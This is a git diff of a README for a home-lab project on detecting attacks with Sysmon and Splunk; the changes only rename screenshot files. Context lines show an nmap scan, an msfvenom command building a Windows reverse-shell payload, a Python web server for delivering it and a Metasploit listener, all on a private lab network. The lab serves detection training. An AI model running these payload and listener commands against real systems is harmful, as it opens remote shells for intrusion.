@@ -26,7 +26,7 @@ All three virtual machines operate within a segmented host-only/internal network
 | **Victim Endpoint** | Windows 10 (Build 19045) | `DESKTOP-OTC250V` (`socuser`) | `192.168.100.20` | `Sysmon64`, `Splunk Universal Forwarder` |
 | **SIEM Server** | Ubuntu Linux | `ubuntu26` | `192.168.100.10` | `Splunk Enterprise` (Receiving on `TCP/9997`, Web UI on `TCP/8000`, `index=sysmon`) |
 
-![VirtualBox Lab Setup](screenshots/02-virtualbox-vms.png)
+![VirtualBox Lab Setup](screenshots/01.png)
 
 ### Telemetry Ingestion Pipeline
 1. **Endpoint Logging:** `Sysmon64` monitors system-level activity on `DESKTOP-OTC250V` and writes structured XML events to `Microsoft-Windows-Sysmon/Operational`.
@@ -49,7 +49,7 @@ nmap -sV -Pn 192.168.100.20
 * Host confirmed active (`0.00028s` latency).
 * Exposed Windows services identified on TCP ports `135` (MSRPC), `139` (NetBIOS), `445` (SMB), `3389` (RDP / Terminal Services), and `5357` (WSDAPI HTTP).
 
-![Nmap Reconnaissance](screenshots/03-nmap-recon.png)
+![Nmap Reconnaissance](screenshots/02-nmap-recon.png)
 
 ---
 
@@ -62,7 +62,7 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.100.30 LPORT=4444 -f exe
 cd ~/Desktop/LAB && ls -lh update.exe && sudo python3 -m http.server 80
 ```
 
-![Payload Delivery](screenshots/04-payload-delivery.png)
+![Payload Delivery](screenshots/03-payload-delivery.png)
 
 ---
 
@@ -77,7 +77,7 @@ msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/shell_rever
 **Post-Exploitation Verification:**
 Running `whoami` and `ipconfig` inside the C2 shell confirmed full user-level command execution under `desktop-otc250v\socuser` on the `192.168.100.20` interface.
 
-![Reverse Shell C2](screenshots/05-reverse-shell-c2.png)
+![Reverse Shell C2](screenshots/04-reverse-shell-c2.jpg)
 
 ---
 
@@ -174,10 +174,10 @@ SOC-Home-Lab-Attack-Detection/
 ├── README.md
 └── screenshots/
     ├── 01-lab-architecture.png
-    ├── 02-virtualbox-vms.png
-    ├── 03-nmap-recon.png
-    ├── 04-payload-delivery.png
-    ├── 05-reverse-shell-c2.png
+    ├── 01.png
+    ├── 02-nmap-recon.png
+    ├── 03-payload-delivery.png
+    ├── 04-reverse-shell-c2.jpg
     ├── 06-splunk-c2-network.png
     ├── 07-splunk-persistence-detection.png
     └── 08-splunk-alert.png
